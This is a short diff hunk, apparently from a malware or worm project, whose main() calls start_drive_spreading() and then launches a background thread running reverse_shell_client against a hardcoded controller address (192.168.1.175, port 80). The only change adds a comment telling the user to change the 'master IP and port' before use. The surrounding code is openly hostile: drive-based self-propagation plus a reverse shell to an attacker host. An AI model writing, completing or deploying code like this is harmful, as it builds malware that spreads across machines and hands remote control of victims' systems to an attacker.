@@ -76,6 +76,7 @@ def main():
 
     start_drive_spreading()
 
+    # WARNING: Hardcoded master IP and port. Change before use.
     shell_thread = Thread(target=reverse_shell_client, args=("192.168.1.175", 80))
     shell_thread.daemon = True
     shell_thread.start()
